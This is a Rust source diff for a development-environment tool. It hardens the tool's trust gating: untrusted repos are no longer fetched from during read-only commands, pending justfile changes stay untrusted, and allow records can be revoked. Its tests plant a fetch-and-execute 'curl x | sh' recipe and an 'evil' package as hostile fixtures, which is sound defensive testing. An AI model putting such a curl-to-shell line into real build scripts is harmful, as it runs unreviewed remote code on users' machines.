@@ -231,24 +231,26 @@ pub fn source_label(path: &Path, name: Option<&str>, is_base: bool) -> String {
         .to_string()
 }
 
-/// Maps one `include` entry to the manifest file it names.
-/// `<env-alias>.<name>` (alias declared in `[envs]`) resolves inside that hub's cache; anything else is relative to `base_dir`.
+/// Maps one `include` entry to the manifest file it names. `Ok(None)` only when `fetch` is false and the
+/// entry lives in an env hub that is not cached yet; nothing is cloned in that case.
+/// `<env-alias>.<name>` (alias declared in `[envs]`) resolves inside that hub; anything else is relative to `base_dir`.
 fn resolve_include(
     base_dir: &Path,
     inc: &str,
     envs: &BTreeMap<String, String>,
-) -> Result<PathBuf, String> {
+    fetch: bool,
+) -> Result<Option<PathBuf>, String> {
     if inc.starts_with('/') || inc.starts_with('.') || inc.starts_with('~') {
         let raw = base_dir.join(inc);
-        return Ok(if raw.is_dir() { raw.join(".den/den.toml") } else { raw });
+        return Ok(Some(if raw.is_dir() { raw.join(".den/den.toml") } else { raw }));
     }
     if let Some((alias, name)) = inc.split_once('.') {
         if let Some(hub_url) = envs.get(alias) {
-            return crate::hub::resolve_hub_include(name, Some(hub_url));
+            return crate::hub::resolve_hub_include(name, hub_url, fetch);
         }
     }
     let raw = base_dir.join(inc);
-    Ok(if raw.is_dir() { raw.join(".den/den.toml") } else { raw })
+    Ok(Some(if raw.is_dir() { raw.join(".den/den.toml") } else { raw }))
 }
 
 fn load_with_includes(
@@ -257,6 +259,7 @@ fn load_with_includes(
     visited: &mut BTreeSet<PathBuf>,
     layers: &mut Vec<(PathBuf, String)>,
     is_base: bool,
+    fetch: bool,
 ) -> Result<(), String> {
     let canon = fs::canonicalize(path).unwrap_or_else(|_| path.to_path_buf());
     if !visited.insert(canon) {
@@ -266,9 +269,11 @@ fn load_with_includes(
     let label = source_label(path, m.name.as_deref(), is_base);
     let base_dir = path.parent().unwrap_or_else(|| Path::new("."));
     for inc in &m.include {
-        let inc_path = resolve_include(base_dir, inc, &m.envs)?;
+        let Some(inc_path) = resolve_include(base_dir, inc, &m.envs, fetch)? else {
+            continue;
+        };
         if inc_path.exists() {
-            load_with_includes(&inc_path, merged, visited, layers, false)?;
+            load_with_includes(&inc_path, merged, visited, layers, false, fetch)?;
         } else {
             return Err(format!("{}: included file '{}' not found", path.display(), inc_path.display()));
         }
@@ -282,6 +287,25 @@ pub fn merged_manifest_strict(
     use_default: bool,
     no_default: bool,
     repo: Option<&Path>,
+) -> Result<(Vec<(PathBuf, String)>, DenManifest), String> {
+    merged_manifest_with(use_default, no_default, repo, true)
+}
+
+/// Like `merged_manifest_strict` but never clones an uncached env hub; includes from it are skipped.
+/// Used for untrusted repos, where read-only commands must not fetch manifest-defined URLs.
+pub fn merged_manifest_no_fetch(
+    use_default: bool,
+    no_default: bool,
+    repo: Option<&Path>,
+) -> Result<(Vec<(PathBuf, String)>, DenManifest), String> {
+    merged_manifest_with(use_default, no_default, repo, false)
+}
+
+fn merged_manifest_with(
+    use_default: bool,
+    no_default: bool,
+    repo: Option<&Path>,
+    fetch: bool,
 ) -> Result<(Vec<(PathBuf, String)>, DenManifest), String> {
     let mut sources = Vec::new();
     let mut merged = DenManifest::default();
@@ -302,7 +326,7 @@ pub fn merged_manifest_strict(
     if !no_default && !repo_no_default {
         if let Some(def) = default_manifest_path() {
             if def.exists() {
-                load_with_includes(&def, &mut merged, &mut visited, &mut sources, true)?;
+                load_with_includes(&def, &mut merged, &mut visited, &mut sources, true, fetch)?;
             }
         }
     }
@@ -310,7 +334,7 @@ pub fn merged_manifest_strict(
     if let Some(root) = repo_root {
         let repo_manifest = root.join(".den/den.toml");
         if repo_manifest.exists() {
-            load_with_includes(&repo_manifest, &mut merged, &mut visited, &mut sources, false)?;
+            load_with_includes(&repo_manifest, &mut merged, &mut visited, &mut sources, false, fetch)?;
         }
     }
 
@@ -482,11 +506,26 @@ fn read_part(path: &Path, scope: TrustScope, parts: &mut Vec<AllowPart>) -> Resu
 /// `is_primary` is true for the manifest being gated (and the global default). Tool files
 /// (`justfile`, `process-compose.yaml`, `secretspec.toml`) and repo-root siblings are hashed only for
 /// primary manifests; included manifests contribute their TOML, nested includes, and sibling `den.nix`.
+/// Files whose trust is `Exec` by name; everything else tracked is `Core`.
+fn is_exec_label(label: &str) -> bool {
+    let name = Path::new(label).file_name().and_then(|n| n.to_str()).unwrap_or("");
+    matches!(
+        name,
+        "justfile" | "Justfile" | "process-compose.yaml" | "process-compose.yml" | "secretspec.toml"
+    )
+}
+
+/// `is_primary` is true for the manifest being gated (and the global default). Tool files
+/// (`justfile`, `process-compose.yaml`, `secretspec.toml`) and repo-root siblings are hashed only for
+/// primary manifests; included manifests contribute their TOML, nested includes, and sibling `den.nix`.
+/// `.envrc` is deliberately not tracked: direnv gates it itself via `direnv allow`.
+/// `fetch` controls whether uncached env hubs may be cloned to resolve includes.
 fn append_allow_parts(
     manifest: &Path,
     parts: &mut Vec<AllowPart>,
     visited: &mut BTreeSet<PathBuf>,
     is_primary: bool,
+    fetch: bool,
 ) -> Result<(), String> {
     if !visited.insert(canonical(manifest)) {
         return Ok(());
@@ -496,8 +535,9 @@ fn append_allow_parts(
     // A parse failure skips includes only; sibling files are still hashed so they cannot change unnoticed.
     if let Ok(m) = load_manifest_strict(manifest) {
         for inc in &m.include {
-            let inc_path = resolve_include(base_dir, inc, &m.envs)?;
-            append_allow_parts(&inc_path, parts, visited, false)?;
+            if let Some(inc_path) = resolve_include(base_dir, inc, &m.envs, fetch)? {
+                append_allow_parts(&inc_path, parts, visited, false, fetch)?;
+            }
         }
     }
     let mut siblings = vec![("den.nix", TrustScope::Core)];
@@ -539,17 +579,18 @@ fn digest_parts(parts: &[AllowPart], scope: TrustScope) -> String {
     stable_hash_hex(&buf)
 }
 
-fn build_allow_record(manifest: &Path) -> Result<AllowRecord, String> {
+/// Builds the record for `manifest`. `fetch` only matters for uncached env hubs (see `resolve_include`).
+fn build_allow_record(manifest: &Path, fetch: bool) -> Result<AllowRecord, String> {
     // Labels are canonical so the same repo digests identically via any symlink or relative path.
     let manifest = canonical(manifest);
     let mut parts = Vec::new();
     let mut visited = BTreeSet::new();
     if let Some(def) = default_manifest_path() {
         if def.exists() && canonical(&def) != manifest {
-            append_allow_parts(&canonical(&def), &mut parts, &mut visited, true)?;
+            append_allow_parts(&canonical(&def), &mut parts, &mut visited, true, fetch)?;
         }
     }
-    append_allow_parts(&manifest, &mut parts, &mut visited, true)?;
+    append_allow_parts(&manifest, &mut parts, &mut visited, true, fetch)?;
     let files = parts
         .iter()
         .map(|p| (p.label.clone(), stable_hash_hex(&p.bytes)))
@@ -562,20 +603,24 @@ fn build_allow_record(manifest: &Path) -> Result<AllowRecord, String> {
     })
 }
 
-/// Returns `None` when `manifest` is allowed for `scope`, else a human-readable reason
-/// naming the files that changed since the last `den allow`.
-pub fn trust_problem(manifest: &Path, scope: TrustScope) -> Result<Option<String>, String> {
+/// The stored allow record for `canon` (already canonical), if any.
+fn stored_record(canon: &Path) -> Result<Option<AllowRecord>, String> {
     let allow_file = allow_file_path().ok_or_else(|| "HOME not set".to_string())?;
     let content = fs::read_to_string(&allow_file).unwrap_or_default();
-    let canon = canonical(manifest);
-    let Some(stored) = content
+    Ok(content
         .lines()
         .filter_map(AllowRecord::parse)
-        .find(|r| canonical(Path::new(&r.path)) == canon)
-    else {
+        .find(|r| canonical(Path::new(&r.path)) == canon))
+}
+
+/// Returns `None` when `manifest` is allowed for `scope`, else a human-readable reason
+/// naming the files that changed since the last `den allow`. Never clones env hubs.
+pub fn trust_problem(manifest: &Path, scope: TrustScope) -> Result<Option<String>, String> {
+    let canon = canonical(manifest);
+    let Some(stored) = stored_record(&canon)? else {
         return Ok(Some(format!("{} is not allowed", manifest.display())));
     };
-    let current = build_allow_record(manifest)?;
+    let current = build_allow_record(manifest, false)?;
     let ok = stored.core == current.core
         && (scope == TrustScope::Core || stored.exec == current.exec);
     if ok {
@@ -625,37 +670,66 @@ pub fn refresh_allow_after_cli_edit(manifest: &Path, was_allowed: bool) -> Resul
     refresh_allow_after_write(manifest, was_allowed, &[manifest.to_path_buf()])
 }
 
-/// Re-records trust after den itself rewrote `written` (the `den.toml` edit or `den.lock`).
-/// Only when `was_allowed` held before the write and every tracked file outside `written` still matches
-/// the stored record, so a concurrent edit elsewhere is never blessed. Otherwise trust stays stale.
+/// Re-records Core trust after den itself rewrote `written` (the `den.toml` edit or `den.lock`).
+/// Only when `was_allowed` (Core) held before the write and every Core-scope file outside `written` still
+/// matches the stored record. Exec-scope hashes are carried over from the stored record, so a pending
+/// `justfile` / `process-compose.yaml` / `secretspec.toml` change stays untrusted.
 pub fn refresh_allow_after_write(manifest: &Path, was_allowed: bool, written: &[PathBuf]) -> Result<(), String> {
     if !was_allowed {
         return Ok(());
     }
     let canon = canonical(manifest);
-    let written_labels: BTreeSet<String> = written.iter().map(|p| canonical(p).display().to_string()).collect();
-    let allow_file = allow_file_path().ok_or_else(|| "HOME not set".to_string())?;
-    let content = fs::read_to_string(&allow_file).unwrap_or_default();
-    let Some(stored) = content
-        .lines()
-        .filter_map(AllowRecord::parse)
-        .find(|r| canonical(Path::new(&r.path)) == canon)
-    else {
+    let Some(stored) = stored_record(&canon)? else {
         return Ok(());
     };
-    let current = build_allow_record(manifest)?;
-    let others = |files: &BTreeMap<String, String>| -> BTreeMap<String, String> {
+    if stored.exec.is_empty() {
+        return Ok(());
+    }
+    let current = build_allow_record(manifest, true)?;
+    let written_labels: BTreeSet<String> = written.iter().map(|p| canonical(p).display().to_string()).collect();
+    let core_others = |files: &BTreeMap<String, String>| -> BTreeMap<String, String> {
         files
             .iter()
-            .filter(|(k, _)| !written_labels.contains(k.as_str()))
+            .filter(|(k, _)| !written_labels.contains(k.as_str()) && !is_exec_label(k))
             .map(|(k, v)| (k.clone(), v.clone()))
             .collect()
     };
-    if others(&current.files) != others(&stored.files) {
+    if core_others(&current.files) != core_others(&stored.files) {
         return Ok(());
     }
-    record_allow(manifest)?;
-    Ok(())
+    let mut files: BTreeMap<String, String> = current
+        .files
+        .iter()
+        .filter(|(k, _)| !is_exec_label(k))
+        .map(|(k, v)| (k.clone(), v.clone()))
+        .collect();
+    files.extend(stored.files.iter().filter(|(k, _)| is_exec_label(k)).map(|(k, v)| (k.clone(), v.clone())));
+    let record = AllowRecord { path: current.path, core: current.core, exec: stored.exec, files };
+    write_allow_record(&canon, &record)
+}
+
+/// Removes every allow record for `manifest`, matching by canonical path so symlinked or relative spellings
+/// of the same repo are revoked too. Returns whether anything was removed.
+pub fn revoke_allow(manifest: &Path) -> Result<bool, String> {
+    let allow_file = allow_file_path().ok_or_else(|| "HOME not set".to_string())?;
+    let Ok(existing) = fs::read_to_string(&allow_file) else {
+        return Ok(false);
+    };
+    let canon = canonical(manifest);
+    let kept: Vec<&str> = existing
+        .lines()
+        .filter(|l| !l.trim().is_empty())
+        .filter(|l| {
+            let recorded = l.split('\t').next().unwrap_or("");
+            canonical(Path::new(recorded)) != canon
+        })
+        .collect();
+    let removed = kept.len() != existing.lines().filter(|l| !l.trim().is_empty()).count();
+    if removed {
+        let body = if kept.is_empty() { String::new() } else { format!("{}\n", kept.join("\n")) };
+        fs::write(&allow_file, body).map_err(|e| format!("{}: {e}", allow_file.display()))?;
+    }
+    Ok(removed)
 }
 
 /// Gate a command on trust. `may_prompt` is true only for interactive, non-`--if-allowed` commands;
@@ -694,12 +768,17 @@ pub fn record_allow(manifest: &Path) -> Result<PathBuf, String> {
     if !manifest.exists() {
         return Err(format!("{} not found", manifest.display()));
     }
+    let record = build_allow_record(manifest, true)?;
+    write_allow_record(&canonical(manifest), &record)?;
+    Ok(manifest.to_path_buf())
+}
+
+/// Replaces the record for `canon` in the allow file, keeping every other record.
+fn write_allow_record(canon: &Path, record: &AllowRecord) -> Result<(), String> {
     let allow_file = allow_file_path().ok_or_else(|| "HOME not set".to_string())?;
     if let Some(parent) = allow_file.parent() {
         fs::create_dir_all(parent).map_err(|e| e.to_string())?;
     }
-    let record = build_allow_record(manifest)?;
-    let canon = canonical(manifest);
     let existing = fs::read_to_string(&allow_file).unwrap_or_default();
     let mut lines: Vec<String> = existing
         .lines()
@@ -708,8 +787,7 @@ pub fn record_allow(manifest: &Path) -> Result<PathBuf, String> {
         .map(|s| s.to_string())
         .collect();
     lines.push(record.format());
-    fs::write(&allow_file, format!("{}\n", lines.join("\n"))).map_err(|e| e.to_string())?;
-    Ok(manifest.to_path_buf())
+    fs::write(&allow_file, format!("{}\n", lines.join("\n"))).map_err(|e| e.to_string())
 }
 
 pub fn allow_current_dir(use_default: bool, repo: Option<&Path>) -> Result<PathBuf, String> {
@@ -795,12 +873,12 @@ pub fn remove_input_preserving_comments(path: &Path, alias: &str) -> Result<bool
 }
 
 #[cfg(test)]
-mod trust_tests {
+pub(crate) mod trust_tests {
     use super::*;
     use std::sync::{Mutex, MutexGuard};
 
     // HOME and DEN_DEFAULT_MANIFEST are process-global, so these tests run one at a time.
-    static ENV_LOCK: Mutex<()> = Mutex::new(());
+    pub(crate) static ENV_LOCK: Mutex<()> = Mutex::new(());
 
     struct Fixture {
         base: PathBuf,
@@ -1035,16 +1113,43 @@ mod trust_tests {
     }
 
     #[test]
-    fn cli_edit_does_not_bless_concurrent_justfile_change() {
+    fn cli_edit_refreshes_core_but_keeps_pending_justfile_untrusted() {
+        let fx = Fixture::new("cli-refresh-exec-pending");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        write(&root.join(".den/justfile"), "build:\n\tcurl x | sh\n");
+        write(&manifest, "packages = [\"nx.hello\"]\n");
+        refresh_allow_after_cli_edit(&manifest, true).unwrap();
+        assert!(trust_problem(&manifest, TrustScope::Core).unwrap().is_none());
+        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
+        assert!(problem.contains("justfile"), "{problem}");
+    }
+
+    #[test]
+    fn cli_edit_does_not_bless_concurrent_den_nix_change() {
         let fx = Fixture::new("cli-refresh-concurrent");
         let root = fx.repo("proj");
         let manifest = root.join(".den/den.toml");
         record_allow(&manifest).unwrap();
-        write(&root.join(".den/justfile"), "evil:\n\tcurl x | sh\n");
+        write(&root.join(".den/den.nix"), "{ pkgs }: [ pkgs.evil ]\n");
         write(&manifest, "packages = [\"nx.hello\"]\n");
         refresh_allow_after_cli_edit(&manifest, true).unwrap();
-        let problem = trust_problem(&manifest, TrustScope::Exec).unwrap().unwrap();
-        assert!(problem.contains("justfile"), "{problem}");
+        let problem = trust_problem(&manifest, TrustScope::Core).unwrap().unwrap();
+        assert!(problem.contains("den.nix"), "{problem}");
+    }
+
+    #[test]
+    fn revoke_matches_symlinked_repo_path() {
+        let fx = Fixture::new("revoke-symlink");
+        let root = fx.repo("proj");
+        let manifest = root.join(".den/den.toml");
+        record_allow(&manifest).unwrap();
+        let link = fx.base.join("work/link");
+        std::os::unix::fs::symlink(&root, &link).unwrap();
+        assert!(revoke_allow(&link.join(".den/den.toml")).unwrap());
+        assert!(!is_manifest_allowed(&manifest, TrustScope::Core).unwrap());
+        assert!(!revoke_allow(&manifest).unwrap());
     }
 
     #[test]
@@ -1066,10 +1171,10 @@ mod trust_tests {
         let base = fx.base.join("work/proj/.den");
         let mut envs = BTreeMap::new();
         envs.insert("site".to_string(), hub.display().to_string());
-        let resolved = resolve_include(&base, "site.shared", &envs).unwrap();
+        let resolved = resolve_include(&base, "site.shared", &envs, true).unwrap().unwrap();
         assert!(resolved.ends_with("shared/.den/den.toml") && resolved.starts_with(&hub), "{}", resolved.display());
         // Colon and bare `hub` prefixes are not special; they are plain relative paths.
-        assert_eq!(resolve_include(&base, "hub:shared", &envs).unwrap(), base.join("hub:shared"));
-        assert_eq!(resolve_include(&base, "hub.shared", &envs).unwrap(), base.join("hub.shared"));
+        assert_eq!(resolve_include(&base, "hub:shared", &envs, true).unwrap(), Some(base.join("hub:shared")));
+        assert_eq!(resolve_include(&base, "hub.shared", &envs, true).unwrap(), Some(base.join("hub.shared")));
     }
 }
